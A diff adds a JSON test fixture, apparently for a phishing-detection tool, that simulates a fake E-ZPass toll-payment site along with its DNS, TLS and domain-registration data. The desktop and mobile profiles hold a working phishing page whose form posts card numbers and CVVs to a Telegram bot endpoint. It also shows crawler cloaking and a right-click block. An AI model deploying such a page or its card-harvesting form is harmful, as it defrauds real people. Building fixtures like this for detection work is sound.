@@ -1,0 +1,60 @@
+{
+ "url": "https://ezpass-tollpay.top/pay",
+ "now": "2026-12-07",
+ "note": "Synthetic toll-payment phishing page.",
+ "routes": {
+  "https://ezpass-tollpay.top/pay": {
+   "profiles": {
+    "desktop": {
+     "text": "<!doctype html><html><head><title>E-ZPass - Pay Outstanding Toll</title></head><body>\n<img src=\"/img/ezpass-logo.png\" alt=\"E-ZPass logo\"><h1>E-ZPass Toll Services</h1>\n<p>You have an unpaid toll balance of $4.15. Pay within 24 hours to avoid a late fee and suspension of your license.</p>\n<form action=\"https://api.telegram.org/bot123:ABC/sendMessage\" method=\"post\">\n<input name=\"fullname\" placeholder=\"Full name\"><input name=\"cardnumber\" autocomplete=\"cc-number\" placeholder=\"Card number\">\n<input name=\"exp\" placeholder=\"MM/YY\"><input name=\"cvv\" placeholder=\"CVV\"><input name=\"zip\"><button>Pay now</button></form>\n<script>document.addEventListener('contextmenu', e => e.preventDefault());</script></body></html>",
+     "status": 200,
+     "headers": {
+      "content-type": "text/html"
+     }
+    },
+    "mobile": {
+     "text": "<!doctype html><html><head><title>E-ZPass - Pay Outstanding Toll</title></head><body>\n<img src=\"/img/ezpass-logo.png\" alt=\"E-ZPass logo\"><h1>E-ZPass Toll Services</h1>\n<p>You have an unpaid toll balance of $4.15. Pay within 24 hours to avoid a late fee and suspension of your license.</p>\n<form action=\"https://api.telegram.org/bot123:ABC/sendMessage\" method=\"post\">\n<input name=\"fullname\" placeholder=\"Full name\"><input name=\"cardnumber\" autocomplete=\"cc-number\" placeholder=\"Card number\">\n<input name=\"exp\" placeholder=\"MM/YY\"><input name=\"cvv\" placeholder=\"CVV\"><input name=\"zip\"><button>Pay now</button></form>\n<script>document.addEventListener('contextmenu', e => e.preventDefault());</script></body></html>",
+     "status": 200,
+     "headers": {
+      "content-type": "text/html"
+     }
+    },
+    "crawler": {
+     "text": "<html><body>Welcome</body></html>",
+     "status": 200,
+     "headers": {
+      "content-type": "text/html"
+     }
+    }
+   }
+  },
+  "https://rdap.org/domain/ezpass-tollpay.top": {
+   "text": "{\"objectClassName\": \"domain\", \"events\": [{\"eventAction\": \"registration\", \"eventDate\": \"2026-12-01T00:00:00Z\"}, {\"eventAction\": \"expiration\", \"eventDate\": \"2027-12-01T00:00:00Z\"}], \"status\": [\"active\"], \"entities\": [{\"roles\": [\"registrar\"], \"vcardArray\": [\"vcard\", [[\"version\", {}, \"text\", \"4.0\"], [\"fn\", {}, \"text\", \"Example Registrar\"]]]}]}",
+   "status": 200,
+   "headers": {
+    "content-type": "application/rdap+json"
+   }
+  }
+ },
+ "dns": {
+  "ezpass-tollpay.top MX": [],
+  "ezpass-tollpay.top TXT": [],
+  "_dmarc.ezpass-tollpay.top TXT": [],
+  "ezpass-tollpay.top CAA": [],
+  "ezpass-tollpay.top DS": [],
+  "ezpass-tollpay.top NS": [
+   "ns1.cheapdns.example."
+  ]
+ },
+ "tls": {
+  "ezpass-tollpay.top": {
+   "subject_o": null,
+   "issuer": "Let's Encrypt",
+   "not_before": "2026-12-01",
+   "not_after": "2027-03-01",
+   "san": [
+    "ezpass-tollpay.top"
+   ]
+  }
+ }
+}
